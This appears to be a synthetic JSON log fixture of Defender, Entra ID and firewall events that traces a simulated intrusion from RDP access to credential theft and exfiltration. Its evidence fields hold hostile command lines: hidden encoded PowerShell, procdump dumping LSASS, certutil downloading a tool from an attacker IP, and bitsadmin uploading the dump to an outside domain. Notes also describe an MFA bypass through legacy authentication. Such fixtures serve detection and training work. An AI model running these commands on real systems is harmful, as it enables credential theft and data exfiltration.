@@ -1,0 +1,2198 @@
+﻿[
+    {
+        "event_id":  "def-0001-alert-ps-encoded",
+        "timestamp":  "2026-04-19T08:25:05Z",
+        "source_system":  "DefenderForEndpoint",
+        "event_type":  "alert",
+        "severity":  "high",
+        "entities":  {
+                         "user":  "svc_backup",
+                         "host":  "WS-042",
+                         "process":  "powershell.exe"
+                     },
+        "raw_data":  {
+                         "alertId":  "da-20260419-00001",
+                         "title":  "Suspicious PowerShell encoded command execution",
+                         "category":  "Execution",
+                         "severity":  "High",
+                         "status":  "New",
+                         "mitreTechniques":  [
+                                                 "T1059.001"
+                                             ],
+                         "description":  "A PowerShell process was launched with a Base64-encoded command (-Enc flag) in hidden window mode. This is a common technique used by attackers to obfuscate malicious scripts.",
+                         "machineId":  "ws-042-machine-guid",
+                         "machineName":  "WS-042",
+                         "evidence":  [
+                                          {
+                                              "entityType":  "Process",
+                                              "processId":  6732,
+                                              "processCommandLine":  "powershell.exe -NoP -NonI -W Hidden -Enc JABjAGwAaQBlAG4AdAAgAD0AIABOAGUAdwAtAE8AYgBqAGUAYwB0AA==",
+                                              "parentProcessId":  3724,
+                                              "parentProcessName":  "explorer.exe"
+                                          }
+                                      ],
+                         "firstEventTime":  "2026-04-19T08:25:01Z",
+                         "lastEventTime":  "2026-04-19T08:25:05Z",
+                         "resolvedTime":  null,
+                         "detectorId":  "defender-av-behavioral"
+                     },
+        "tags":  [
+
+                 ],
+        "relationships":  [
+                              {
+                                  "related_event_id":  "sys-0001-evt1-ps-created",
+                                  "relationship_type":  "alert_triggered_by"
+                              },
+                              {
+                                  "related_event_id":  "ws-0004-4688-explorer-spawns-ps",
+                                  "relationship_type":  "alert_triggered_by"
+                              }
+                          ]
+    },
+    {
+        "event_id":  "def-0002-alert-procdump-cred",
+        "timestamp":  "2026-04-19T08:27:48Z",
+        "source_system":  "DefenderForEndpoint",
+        "event_type":  "alert",
+        "severity":  "critical",
+        "entities":  {
+                         "user":  "svc_backup",
+                         "host":  "WS-042",
+                         "process":  "procdump64.exe",
+                         "file":  "C:\\Windows\\Temp\\lsass.dmp"
+                     },
+        "raw_data":  {
+                         "alertId":  "da-20260419-00002",
+                         "title":  "Credential dumping tool detected: procdump targeting LSASS",
+                         "category":  "CredentialAccess",
+                         "severity":  "Critical",
+                         "status":  "New",
+                         "mitreTechniques":  [
+                                                 "T1003.001"
+                                             ],
+                         "description":  "The Sysinternals ProcDump tool was used to create a full memory dump of the Local Security Authority Subsystem Service (lsass.exe). Attackers use LSASS dumps to extract plaintext passwords and NTLM hashes offline.",
+                         "machineId":  "ws-042-machine-guid",
+                         "machineName":  "WS-042",
+                         "evidence":  [
+                                          {
+                                              "entityType":  "Process",
+                                              "processId":  15394,
+                                              "processCommandLine":  "procdump64.exe -accepteula -ma lsass.exe C:\\Windows\\Temp\\lsass.dmp",
+                                              "parentProcessId":  11024,
+                                              "parentProcessName":  "cmd.exe"
+                                          },
+                                          {
+                                              "entityType":  "File",
+                                              "filePath":  "C:\\Windows\\Temp\\lsass.dmp",
+                                              "fileSize":  52428800,
+                                              "sha256":  "9F86D081884C7D659A2FEAA0C55AD015A3BF4F1B2B0B822CD15D6C15B0F00A08"
+                                          }
+                                      ],
+                         "firstEventTime":  "2026-04-19T08:27:44Z",
+                         "lastEventTime":  "2026-04-19T08:27:52Z",
+                         "resolvedTime":  null,
+                         "detectorId":  "defender-edr-credential-theft"
+                     },
+        "tags":  [
+
+                 ],
+        "relationships":  [
+                              {
+                                  "related_event_id":  "sys-0004-evt1-procdump-created",
+                                  "relationship_type":  "alert_triggered_by"
+                              },
+                              {
+                                  "related_event_id":  "sys-0005-evt10-lsass-dump",
+                                  "relationship_type":  "alert_triggered_by"
+                              },
+                              {
+                                  "related_event_id":  "sys-0006-evt11-lsass-dmp-written",
+                                  "relationship_type":  "alert_triggered_by"
+                              }
+                          ]
+    },
+    {
+        "event_id":  "def-0003-alert-lsass-memory-access",
+        "timestamp":  "2026-04-19T08:27:46Z",
+        "source_system":  "DefenderForEndpoint",
+        "event_type":  "alert",
+        "severity":  "critical",
+        "entities":  {
+                         "user":  "svc_backup",
+                         "host":  "WS-042",
+                         "process":  "procdump64.exe"
+                     },
+        "raw_data":  {
+                         "alertId":  "da-20260419-00003",
+                         "title":  "Suspicious process memory access to lsass.exe",
+                         "category":  "CredentialAccess",
+                         "severity":  "Critical",
+                         "status":  "New",
+                         "mitreTechniques":  [
+                                                 "T1003.001"
+                                             ],
+                         "description":  "A non-system process (procdump64.exe) requested PROCESS_ALL_ACCESS (0x1fffff) on lsass.exe. This level of access is not required for legitimate use and strongly indicates credential theft attempt.",
+                         "machineId":  "ws-042-machine-guid",
+                         "machineName":  "WS-042",
+                         "evidence":  [
+                                          {
+                                              "entityType":  "Process",
+                                              "processId":  15394,
+                                              "processName":  "procdump64.exe",
+                                              "processPath":  "C:\\Windows\\Temp\\procdump64.exe"
+                                          },
+                                          {
+                                              "entityType":  "Process",
+                                              "processId":  704,
+                                              "processName":  "lsass.exe",
+                                              "processPath":  "C:\\Windows\\System32\\lsass.exe",
+                                              "note":  "Target process â€” LSASS holds all active session credentials"
+                                          }
+                                      ],
+                         "grantedAccess":  "0x1fffff",
+                         "firstEventTime":  "2026-04-19T08:27:45Z",
+                         "lastEventTime":  "2026-04-19T08:27:45Z",
+                         "resolvedTime":  null,
+                         "detectorId":  "defender-edr-lsass-protection"
+                     },
+        "tags":  [
+
+                 ],
+        "relationships":  [
+                              {
+                                  "related_event_id":  "sys-0005-evt10-lsass-dump",
+                                  "relationship_type":  "alert_triggered_by"
+                              },
+                              {
+                                  "related_event_id":  "def-0002-alert-procdump-cred",
+                                  "relationship_type":  "correlated_alert"
+                              }
+                          ]
+    },
+    {
+        "event_id":  "def-0004-alert-certutil-download",
+        "timestamp":  "2026-04-19T08:29:06Z",
+        "source_system":  "DefenderForEndpoint",
+        "event_type":  "alert",
+        "severity":  "high",
+        "entities":  {
+                         "user":  "svc_backup",
+                         "host":  "WS-042",
+                         "process":  "certutil.exe",
+                         "ip_destination":  "185.220.101.45"
+                     },
+        "raw_data":  {
+                         "alertId":  "da-20260419-00004",
+                         "title":  "Living-off-the-land binary used for file download: certutil",
+                         "category":  "DefenseEvasion",
+                         "severity":  "High",
+                         "status":  "New",
+                         "mitreTechniques":  [
+                                                 "T1105",
+                                                 "T1218.003"
+                                             ],
+                         "description":  "certutil.exe, a legitimate Windows binary, was used with the -urlcache and -split flags to download an executable from an external IP address. This is a known LOLBin (Living-Off-the-Land Binary) technique to bypass application whitelisting.",
+                         "machineId":  "ws-042-machine-guid",
+                         "machineName":  "WS-042",
+                         "evidence":  [
+                                          {
+                                              "entityType":  "Process",
+                                              "processId":  19713,
+                                              "processCommandLine":  "certutil.exe -urlcache -split -f http://185.220.101.45:8080/tool.exe C:\\Windows\\Temp\\tool.exe",
+                                              "parentProcessName":  "cmd.exe"
+                                          },
+                                          {
+                                              "entityType":  "NetworkConnection",
+                                              "remoteUrl":  "http://185.220.101.45:8080/tool.exe",
+                                              "remoteIp":  "185.220.101.45",
+                                              "remotePort":  8080
+                                          }
+                                      ],
+                         "firstEventTime":  "2026-04-19T08:29:02Z",
+                         "lastEventTime":  "2026-04-19T08:29:08Z",
+                         "resolvedTime":  null,
+                         "detectorId":  "defender-av-lolbin"
+                     },
+        "tags":  [
+
+                 ],
+        "relationships":  [
+                              {
+                                  "related_event_id":  "sys-0007-evt1-certutil-created",
+                                  "relationship_type":  "alert_triggered_by"
+                              },
+                              {
+                                  "related_event_id":  "sys-0008-evt3-certutil-download",
+                                  "relationship_type":  "alert_triggered_by"
+                              }
+                          ]
+    },
+    {
+        "event_id":  "def-0005-alert-exfil-https",
+        "timestamp":  "2026-04-19T08:31:10Z",
+        "source_system":  "DefenderForEndpoint",
+        "event_type":  "alert",
+        "severity":  "critical",
+        "entities":  {
+                         "user":  "svc_backup",
+                         "host":  "WS-042",
+                         "process":  "bitsadmin.exe",
+                         "ip_destination":  "104.18.22.45",
+                         "domain":  "cdn-delivery-fast.net"
+                     },
+        "raw_data":  {
+                         "alertId":  "da-20260419-00005",
+                         "title":  "Possible data exfiltration over HTTPS to suspicious external domain",
+                         "category":  "Exfiltration",
+                         "severity":  "Critical",
+                         "status":  "New",
+                         "mitreTechniques":  [
+                                                 "T1041",
+                                                 "T1071.001"
+                                             ],
+                         "description":  "bitsadmin.exe initiated an HTTPS upload of a large file (lsass.dmp, ~50MB) to the domain cdn-delivery-fast.net which has no prior network history in this environment. The domain was registered 14 days ago and resolves to a Tor-adjacent IP range.",
+                         "machineId":  "ws-042-machine-guid",
+                         "machineName":  "WS-042",
+                         "evidence":  [
+                                          {
+                                              "entityType":  "Process",
+                                              "processId":  23572,
+                                              "processCommandLine":  "bitsadmin /transfer exfiljob /upload http://cdn-delivery-fast.net/upload C:\\Windows\\Temp\\lsass.dmp",
+                                              "parentProcessName":  "cmd.exe"
+                                          },
+                                          {
+                                              "entityType":  "NetworkConnection",
+                                              "remoteUrl":  "https://cdn-delivery-fast.net/upload",
+                                              "remoteIp":  "104.18.22.45",
+                                              "remotePort":  443,
+                                              "bytesSent":  52428800,
+                                              "domainRegistrationAge":  "14 days"
+                                          },
+                                          {
+                                              "entityType":  "File",
+                                              "filePath":  "C:\\Windows\\Temp\\lsass.dmp",
+                                              "fileSize":  52428800
+                                          }
+                                      ],
+                         "firstEventTime":  "2026-04-19T08:30:52Z",
+                         "lastEventTime":  "2026-04-19T08:31:10Z",
+                         "resolvedTime":  null,
+                         "detectorId":  "defender-edr-exfiltration"
+                     },
+        "tags":  [
+
+                 ],
+        "relationships":  [
+                              {
+                                  "related_event_id":  "sys-0009-evt1-bitsadmin-created",
+                                  "relationship_type":  "alert_triggered_by"
+                              },
+                              {
+                                  "related_event_id":  "sys-0010-evt3-bitsadmin-exfil",
+                                  "relationship_type":  "alert_triggered_by"
+                              },
+                              {
+                                  "related_event_id":  "def-0002-alert-procdump-cred",
+                                  "relationship_type":  "follows_credential_theft"
+                              }
+                          ]
+    },
+    {
+        "event_id":  "entra-0001-mfa-challenge-fail",
+        "timestamp":  "2026-04-19T08:24:10Z",
+        "source_system":  "EntraID",
+        "event_type":  "authentication",
+        "severity":  "medium",
+        "entities":  {
+                         "user":  "svc_backup@acme.com",
+                         "host":  "WS-042",
+                         "ip_source":  "185.220.101.45",
+                         "domain":  "acme.com"
+                     },
+        "raw_data":  {
+                         "id":  "entra-signin-00001",
+                         "userDisplayName":  "SVC Backup Account",
+                         "userPrincipalName":  "svc_backup@acme.com",
+                         "appDisplayName":  "Microsoft Azure",
+                         "resourceDisplayName":  "Azure Active Directory",
+                         "ipAddress":  "185.220.101.45",
+                         "clientAppUsed":  "Browser",
+                         "status":  {
+                                        "errorCode":  50074,
+                                        "failureReason":  "Strong Authentication is required",
+                                        "additionalDetails":  "MFA required by conditional access policy"
+                                    },
+                         "conditionalAccessStatus":  "failure",
+                         "riskLevel":  "medium",
+                         "riskDetail":  "anonymizedIPAddress",
+                         "riskEventTypes":  [
+                                                "anonymizedIPAddress"
+                                            ],
+                         "location":  {
+                                          "city":  "Unknown",
+                                          "countryOrRegion":  "RU",
+                                          "geoCoordinates":  {
+
+                                                             }
+                                      },
+                         "deviceDetail":  {
+                                              "browser":  "Chrome 120.0",
+                                              "operatingSystem":  "Windows 10"
+                                          },
+                         "note":  "First cloud login attempt â€” MFA challenge fired but attacker has no second factor"
+                     },
+        "tags":  [
+
+                 ],
+        "relationships":  [
+                              {
+                                  "related_event_id":  "ws-0003-4624-rdp-initial",
+                                  "relationship_type":  "same_attacker_session"
+                              }
+                          ]
+    },
+    {
+        "event_id":  "entra-0002-mfa-failed",
+        "timestamp":  "2026-04-19T08:24:45Z",
+        "source_system":  "EntraID",
+        "event_type":  "authentication",
+        "severity":  "high",
+        "entities":  {
+                         "user":  "svc_backup@acme.com",
+                         "ip_source":  "185.220.101.45",
+                         "domain":  "acme.com"
+                     },
+        "raw_data":  {
+                         "id":  "entra-signin-00002",
+                         "userDisplayName":  "SVC Backup Account",
+                         "userPrincipalName":  "svc_backup@acme.com",
+                         "appDisplayName":  "Microsoft Azure",
+                         "resourceDisplayName":  "Azure Active Directory",
+                         "ipAddress":  "185.220.101.45",
+                         "clientAppUsed":  "Browser",
+                         "status":  {
+                                        "errorCode":  50076,
+                                        "failureReason":  "Strong Authentication is required and user did not satisfy it",
+                                        "additionalDetails":  "User did not complete MFA within time limit"
+                                    },
+                         "conditionalAccessStatus":  "failure",
+                         "riskLevel":  "high",
+                         "riskDetail":  "anonymizedIPAddress",
+                         "riskEventTypes":  [
+                                                "anonymizedIPAddress",
+                                                "unfamiliarFeatures"
+                                            ],
+                         "location":  {
+                                          "city":  "Unknown",
+                                          "countryOrRegion":  "RU",
+                                          "geoCoordinates":  {
+
+                                                             }
+                                      },
+                         "deviceDetail":  {
+                                              "browser":  "Chrome 120.0",
+                                              "operatingSystem":  "Windows 10"
+                                          },
+                         "note":  "MFA timed out â€” attacker cannot complete second factor, pivot to legacy auth"
+                     },
+        "tags":  [
+
+                 ],
+        "relationships":  [
+                              {
+                                  "related_event_id":  "entra-0001-mfa-challenge-fail",
+                                  "relationship_type":  "repeated_failure"
+                              }
+                          ]
+    },
+    {
+        "event_id":  "entra-0003-legacy-auth-bypass",
+        "timestamp":  "2026-04-19T08:26:03Z",
+        "source_system":  "EntraID",
+        "event_type":  "authentication",
+        "severity":  "critical",
+        "entities":  {
+                         "user":  "svc_backup@acme.com",
+                         "ip_source":  "185.220.101.45",
+                         "domain":  "acme.com"
+                     },
+        "raw_data":  {
+                         "id":  "entra-signin-00003",
+                         "userDisplayName":  "SVC Backup Account",
+                         "userPrincipalName":  "svc_backup@acme.com",
+                         "appDisplayName":  "Microsoft Exchange Online",
+                         "resourceDisplayName":  "Office 365 Exchange Online",
+                         "ipAddress":  "185.220.101.45",
+                         "clientAppUsed":  "Other clients",
+                         "status":  {
+                                        "errorCode":  0,
+                                        "failureReason":  null,
+                                        "additionalDetails":  "MFA requirement satisfied by claim in the token"
+                                    },
+                         "conditionalAccessStatus":  "notApplied",
+                         "riskLevel":  "high",
+                         "riskDetail":  "anonymizedIPAddress",
+                         "riskEventTypes":  [
+                                                "anonymizedIPAddress",
+                                                "unfamiliarFeatures",
+                                                "maliciousIPAddress"
+                                            ],
+                         "location":  {
+                                          "city":  "Unknown",
+                                          "countryOrRegion":  "RU",
+                                          "geoCoordinates":  {
+
+                                                             }
+                                      },
+                         "deviceDetail":  {
+                                              "browser":  "Unknown",
+                                              "operatingSystem":  "Unknown"
+                                          },
+                         "note":  "SUCCESS via legacy authentication â€” conditional access policy not applied. Attacker bypassed MFA using basic auth protocol (IMAP/SMTP). This is T1078 + T1550."
+                     },
+        "tags":  [
+
+                 ],
+        "relationships":  [
+                              {
+                                  "related_event_id":  "entra-0002-mfa-failed",
+                                  "relationship_type":  "bypass_after_mfa_failure"
+                              },
+                              {
+                                  "related_event_id":  "ws-0003-4624-rdp-initial",
+                                  "relationship_type":  "same_attacker_session"
+                              }
+                          ]
+    },
+    {
+        "event_id":  "entra-0004-sharepoint-access",
+        "timestamp":  "2026-04-19T08:26:55Z",
+        "source_system":  "EntraID",
+        "event_type":  "file_operation",
+        "severity":  "high",
+        "entities":  {
+                         "user":  "svc_backup@acme.com",
+                         "ip_source":  "185.220.101.45",
+                         "domain":  "acme.com"
+                     },
+        "raw_data":  {
+                         "id":  "entra-signin-00004",
+                         "userDisplayName":  "SVC Backup Account",
+                         "userPrincipalName":  "svc_backup@acme.com",
+                         "appDisplayName":  "SharePoint Online",
+                         "resourceDisplayName":  "Office 365 SharePoint Online",
+                         "ipAddress":  "185.220.101.45",
+                         "clientAppUsed":  "Other clients",
+                         "status":  {
+                                        "errorCode":  0,
+                                        "failureReason":  null
+                                    },
+                         "conditionalAccessStatus":  "notApplied",
+                         "riskLevel":  "high",
+                         "riskDetail":  "anonymizedIPAddress",
+                         "riskEventTypes":  [
+                                                "anonymizedIPAddress"
+                                            ],
+                         "location":  {
+                                          "city":  "Unknown",
+                                          "countryOrRegion":  "RU",
+                                          "geoCoordinates":  {
+
+                                                             }
+                                      },
+                         "accessedResources":  [
+                                                   "https://acme.sharepoint.com/sites/Finance/Shared Documents",
+                                                   "https://acme.sharepoint.com/sites/HR/Shared Documents"
+                                               ],
+                         "note":  "Attacker accessed Finance and HR SharePoint document libraries using the bypassed session"
+                     },
+        "tags":  [
+
+                 ],
+        "relationships":  [
+                              {
+                                  "related_event_id":  "entra-0003-legacy-auth-bypass",
+                                  "relationship_type":  "access_after_login"
+                              }
+                          ]
+    },
+    {
+        "event_id":  "entra-0005-azure-portal-access",
+        "timestamp":  "2026-04-19T08:28:20Z",
+        "source_system":  "EntraID",
+        "event_type":  "authentication",
+        "severity":  "critical",
+        "entities":  {
+                         "user":  "svc_backup@acme.com",
+                         "ip_source":  "185.220.101.45",
+                         "domain":  "acme.com"
+                     },
+        "raw_data":  {
+                         "id":  "entra-signin-00005",
+                         "userDisplayName":  "SVC Backup Account",
+                         "userPrincipalName":  "svc_backup@acme.com",
+                         "appDisplayName":  "Azure Portal",
+                         "resourceDisplayName":  "Windows Azure Service Management API",
+                         "ipAddress":  "185.220.101.45",
+                         "clientAppUsed":  "Browser",
+                         "status":  {
+                                        "errorCode":  0,
+                                        "failureReason":  null
+                                    },
+                         "conditionalAccessStatus":  "notApplied",
+                         "riskLevel":  "high",
+                         "riskDetail":  "anonymizedIPAddress",
+                         "riskEventTypes":  [
+                                                "anonymizedIPAddress",
+                                                "maliciousIPAddress"
+                                            ],
+                         "location":  {
+                                          "city":  "Unknown",
+                                          "countryOrRegion":  "RU",
+                                          "geoCoordinates":  {
+
+                                                             }
+                                      },
+                         "note":  "Attacker accessed Azure Portal â€” potential cloud infrastructure reconnaissance or backdoor creation attempt"
+                     },
+        "tags":  [
+
+                 ],
+        "relationships":  [
+                              {
+                                  "related_event_id":  "entra-0003-legacy-auth-bypass",
+                                  "relationship_type":  "access_after_login"
+                              }
+                          ]
+    },
+    {
+        "event_id":  "entra-0006-credential-stuffing-admin",
+        "timestamp":  "2026-04-19T08:29:30Z",
+        "source_system":  "EntraID",
+        "event_type":  "authentication",
+        "severity":  "high",
+        "entities":  {
+                         "user":  "admin@acme.com",
+                         "ip_source":  "185.220.101.45",
+                         "domain":  "acme.com"
+                     },
+        "raw_data":  {
+                         "id":  "entra-signin-00006",
+                         "userDisplayName":  "ACME Admin",
+                         "userPrincipalName":  "admin@acme.com",
+                         "appDisplayName":  "Microsoft Azure",
+                         "resourceDisplayName":  "Azure Active Directory",
+                         "ipAddress":  "185.220.101.45",
+                         "clientAppUsed":  "Browser",
+                         "status":  {
+                                        "errorCode":  50126,
+                                        "failureReason":  "Invalid username or password",
+                                        "additionalDetails":  "The username or password is incorrect"
+                                    },
+                         "conditionalAccessStatus":  "notApplied",
+                         "riskLevel":  "high",
+                         "riskDetail":  "anonymizedIPAddress",
+                         "riskEventTypes":  [
+                                                "anonymizedIPAddress",
+                                                "maliciousIPAddress"
+                                            ],
+                         "location":  {
+                                          "city":  "Unknown",
+                                          "countryOrRegion":  "RU",
+                                          "geoCoordinates":  {
+
+                                                             }
+                                      },
+                         "note":  "Same attacker IP trying admin account â€” credential stuffing using dumped credentials from lsass.dmp"
+                     },
+        "tags":  [
+
+                 ],
+        "relationships":  [
+                              {
+                                  "related_event_id":  "entra-0003-legacy-auth-bypass",
+                                  "relationship_type":  "credential_stuffing_attempt"
+                              },
+                              {
+                                  "related_event_id":  "def-0002-alert-procdump-cred",
+                                  "relationship_type":  "uses_dumped_credentials"
+                              }
+                          ]
+    },
+    {
+        "event_id":  "entra-0007-identity-protection-alert",
+        "timestamp":  "2026-04-19T08:27:00Z",
+        "source_system":  "EntraID",
+        "event_type":  "alert",
+        "severity":  "critical",
+        "entities":  {
+                         "user":  "svc_backup@acme.com",
+                         "ip_source":  "185.220.101.45",
+                         "domain":  "acme.com"
+                     },
+        "raw_data":  {
+                         "id":  "entra-risk-00007",
+                         "alertType":  "IdentityProtection",
+                         "userDisplayName":  "SVC Backup Account",
+                         "userPrincipalName":  "svc_backup@acme.com",
+                         "riskLevel":  "high",
+                         "riskState":  "atRisk",
+                         "riskEventType":  "anonymizedIPAddress",
+                         "riskDetail":  "User signed in from an anonymized IP address (Tor network). This is a strong indicator of malicious activity.",
+                         "detectedDateTime":  "2026-04-19T08:27:00Z",
+                         "lastUpdatedDateTime":  "2026-04-19T08:27:00Z",
+                         "mitreTechniques":  [
+                                                 "T1078",
+                                                 "T1550"
+                                             ],
+                         "recommendedAction":  "Block user, revoke sessions, require password reset",
+                         "note":  "Entra Identity Protection auto-detected the Tor sign-in and raised a high-risk alert"
+                     },
+        "tags":  [
+
+                 ],
+        "relationships":  [
+                              {
+                                  "related_event_id":  "entra-0003-legacy-auth-bypass",
+                                  "relationship_type":  "alert_triggered_by"
+                              },
+                              {
+                                  "related_event_id":  "def-0002-alert-procdump-cred",
+                                  "relationship_type":  "correlated_cloud_alert"
+                              }
+                          ]
+    },
+    {
+        "event_id":  "entra-0008-session-revoked",
+        "timestamp":  "2026-04-19T08:35:00Z",
+        "source_system":  "EntraID",
+        "event_type":  "authentication",
+        "severity":  "medium",
+        "entities":  {
+                         "user":  "svc_backup@acme.com",
+                         "ip_source":  "185.220.101.45",
+                         "domain":  "acme.com"
+                     },
+        "raw_data":  {
+                         "id":  "entra-signin-00008",
+                         "userDisplayName":  "SVC Backup Account",
+                         "userPrincipalName":  "svc_backup@acme.com",
+                         "appDisplayName":  "Microsoft Azure",
+                         "resourceDisplayName":  "Azure Active Directory",
+                         "ipAddress":  "185.220.101.45",
+                         "clientAppUsed":  "Other clients",
+                         "status":  {
+                                        "errorCode":  70011,
+                                        "failureReason":  "The refresh token has expired due to inactivity",
+                                        "additionalDetails":  "Session revoked by administrator due to risk detection"
+                                    },
+                         "conditionalAccessStatus":  "failure",
+                         "riskLevel":  "high",
+                         "riskState":  "remediated",
+                         "note":  "Entra auto-remediation revoked the risky session after Identity Protection alert â€” attacker\u0027s cloud access cut off"
+                     },
+        "tags":  [
+
+                 ],
+        "relationships":  [
+                              {
+                                  "related_event_id":  "entra-0007-identity-protection-alert",
+                                  "relationship_type":  "remediation_of"
+                              },
+                              {
+                                  "related_event_id":  "entra-0003-legacy-auth-bypass",
+                                  "relationship_type":  "revokes_session"
+                              }
+                          ]
+    },
+    {
+        "event_id":  "entra-0009-noise-johndoe-login",
+        "timestamp":  "2026-04-19T09:00:02Z",
+        "source_system":  "EntraID",
+        "event_type":  "authentication",
+        "severity":  "low",
+        "entities":  {
+                         "user":  "john.doe@acme.com",
+                         "ip_source":  "10.0.2.20",
+                         "domain":  "acme.com"
+                     },
+        "raw_data":  {
+                         "id":  "entra-signin-00009",
+                         "userDisplayName":  "John Doe",
+                         "userPrincipalName":  "john.doe@acme.com",
+                         "appDisplayName":  "Microsoft Teams",
+                         "resourceDisplayName":  "Microsoft Teams",
+                         "ipAddress":  "10.0.2.20",
+                         "clientAppUsed":  "Mobile Apps and Desktop clients",
+                         "status":  {
+                                        "errorCode":  0,
+                                        "failureReason":  null
+                                    },
+                         "conditionalAccessStatus":  "success",
+                         "riskLevel":  "none",
+                         "riskDetail":  "none",
+                         "location":  {
+                                          "city":  "Paris",
+                                          "countryOrRegion":  "FR",
+                                          "geoCoordinates":  {
+
+                                                             }
+                                      },
+                         "note":  "Normal employee morning login to Teams from known corporate IP â€” no risk"
+                     },
+        "tags":  [
+
+                 ],
+        "relationships":  [
+                              {
+                                  "related_event_id":  "ws-0014-4624-noise-johndoe",
+                                  "relationship_type":  "same_user_session"
+                              }
+                          ]
+    },
+    {
+        "event_id":  "entra-0010-noise-alice-mobile",
+        "timestamp":  "2026-04-19T08:58:30Z",
+        "source_system":  "EntraID",
+        "event_type":  "authentication",
+        "severity":  "low",
+        "entities":  {
+                         "user":  "alice.smith@acme.com",
+                         "ip_source":  "86.75.30.9",
+                         "domain":  "acme.com"
+                     },
+        "raw_data":  {
+                         "id":  "entra-signin-00010",
+                         "userDisplayName":  "Alice Smith",
+                         "userPrincipalName":  "alice.smith@acme.com",
+                         "appDisplayName":  "Microsoft Outlook",
+                         "resourceDisplayName":  "Office 365 Exchange Online",
+                         "ipAddress":  "86.75.30.9",
+                         "clientAppUsed":  "Mobile Apps and Desktop clients",
+                         "status":  {
+                                        "errorCode":  0,
+                                        "failureReason":  null
+                                    },
+                         "conditionalAccessStatus":  "success",
+                         "riskLevel":  "none",
+                         "riskDetail":  "none",
+                         "location":  {
+                                          "city":  "Paris",
+                                          "countryOrRegion":  "FR",
+                                          "geoCoordinates":  {
+
+                                                             }
+                                      },
+                         "note":  "Alice checking email on mobile phone from home â€” normal activity, MFA passed"
+                     },
+        "tags":  [
+
+                 ],
+        "relationships":  [
+
+                          ]
+    },
+    {
+        "event_id":  "fw-0001-rdp-inbound-attempt",
+        "timestamp":  "2026-04-19T08:20:41Z",
+        "source_system":  "Firewall",
+        "event_type":  "network_connection",
+        "severity":  "medium",
+        "entities":  {
+                         "host":  "WS-042",
+                         "ip_source":  "185.220.101.45",
+                         "ip_destination":  "10.0.1.42"
+                     },
+        "raw_data":  {
+                         "action":  "ALLOW",
+                         "direction":  "INBOUND",
+                         "protocol":  "TCP",
+                         "src_ip":  "185.220.101.45",
+                         "src_port":  54210,
+                         "dst_ip":  "10.0.1.42",
+                         "dst_port":  3389,
+                         "bytes_sent":  980,
+                         "bytes_received":  540,
+                         "duration_seconds":  8,
+                         "rule_matched":  "ALLOW-RDP-INBOUND",
+                         "session_state":  "CLOSED",
+                         "note":  "Short-lived session â€” authentication failed, connection dropped"
+                     },
+        "tags":  [
+
+                 ],
+        "relationships":  [
+                              {
+                                  "related_event_id":  "ws-0001-4625-fail1",
+                                  "relationship_type":  "network_event_for"
+                              }
+                          ]
+    },
+    {
+        "event_id":  "fw-0002-rdp-inbound-success",
+        "timestamp":  "2026-04-19T08:23:09Z",
+        "source_system":  "Firewall",
+        "event_type":  "network_connection",
+        "severity":  "high",
+        "entities":  {
+                         "host":  "WS-042",
+                         "ip_source":  "185.220.101.45",
+                         "ip_destination":  "10.0.1.42"
+                     },
+        "raw_data":  {
+                         "action":  "ALLOW",
+                         "direction":  "INBOUND",
+                         "protocol":  "TCP",
+                         "src_ip":  "185.220.101.45",
+                         "src_port":  54823,
+                         "dst_ip":  "10.0.1.42",
+                         "dst_port":  3389,
+                         "bytes_sent":  182400,
+                         "bytes_received":  94200,
+                         "duration_seconds":  2412,
+                         "rule_matched":  "ALLOW-RDP-INBOUND",
+                         "session_state":  "ESTABLISHED",
+                         "geo_country":  "RU",
+                         "ip_reputation":  "TOR_EXIT_NODE",
+                         "note":  "Long-lived RDP session from Tor exit node â€” sustained attacker session"
+                     },
+        "tags":  [
+
+                 ],
+        "relationships":  [
+                              {
+                                  "related_event_id":  "ws-0003-4624-rdp-initial",
+                                  "relationship_type":  "network_event_for"
+                              },
+                              {
+                                  "related_event_id":  "fw-0001-rdp-inbound-attempt",
+                                  "relationship_type":  "succeeded_after"
+                              }
+                          ]
+    },
+    {
+        "event_id":  "fw-0003-c2-callback-outbound",
+        "timestamp":  "2026-04-19T08:25:22Z",
+        "source_system":  "Firewall",
+        "event_type":  "network_connection",
+        "severity":  "high",
+        "entities":  {
+                         "host":  "WS-042",
+                         "ip_source":  "10.0.1.42",
+                         "ip_destination":  "185.220.101.45"
+                     },
+        "raw_data":  {
+                         "action":  "ALLOW",
+                         "direction":  "OUTBOUND",
+                         "protocol":  "TCP",
+                         "src_ip":  "10.0.1.42",
+                         "src_port":  49823,
+                         "dst_ip":  "185.220.101.45",
+                         "dst_port":  8080,
+                         "bytes_sent":  2048,
+                         "bytes_received":  15360,
+                         "duration_seconds":  4,
+                         "rule_matched":  "ALLOW-OUTBOUND-WEB",
+                         "session_state":  "CLOSED",
+                         "ip_reputation":  "TOR_EXIT_NODE",
+                         "note":  "Outbound to same attacker IP on non-standard port 8080 â€” C2 beacon"
+                     },
+        "tags":  [
+
+                 ],
+        "relationships":  [
+                              {
+                                  "related_event_id":  "sys-0003-evt3-ps-c2-callback",
+                                  "relationship_type":  "network_event_for"
+                              }
+                          ]
+    },
+    {
+        "event_id":  "fw-0004-tool-download-outbound",
+        "timestamp":  "2026-04-19T08:29:04Z",
+        "source_system":  "Firewall",
+        "event_type":  "network_connection",
+        "severity":  "high",
+        "entities":  {
+                         "host":  "WS-042",
+                         "ip_source":  "10.0.1.42",
+                         "ip_destination":  "185.220.101.45"
+                     },
+        "raw_data":  {
+                         "action":  "ALLOW",
+                         "direction":  "OUTBOUND",
+                         "protocol":  "TCP",
+                         "src_ip":  "10.0.1.42",
+                         "src_port":  50102,
+                         "dst_ip":  "185.220.101.45",
+                         "dst_port":  8080,
+                         "bytes_sent":  512,
+                         "bytes_received":  204800,
+                         "duration_seconds":  6,
+                         "rule_matched":  "ALLOW-OUTBOUND-WEB",
+                         "session_state":  "CLOSED",
+                         "ip_reputation":  "TOR_EXIT_NODE",
+                         "note":  "204KB download from attacker-controlled server â€” tool staging"
+                     },
+        "tags":  [
+
+                 ],
+        "relationships":  [
+                              {
+                                  "related_event_id":  "sys-0008-evt3-certutil-download",
+                                  "relationship_type":  "network_event_for"
+                              }
+                          ]
+    },
+    {
+        "event_id":  "fw-0005-rdp-lateral-internal",
+        "timestamp":  "2026-04-19T08:45:20Z",
+        "source_system":  "Firewall",
+        "event_type":  "lateral_movement",
+        "severity":  "critical",
+        "entities":  {
+                         "host":  "SRV-DB-01",
+                         "ip_source":  "10.0.1.42",
+                         "ip_destination":  "10.0.1.50"
+                     },
+        "raw_data":  {
+                         "action":  "ALLOW",
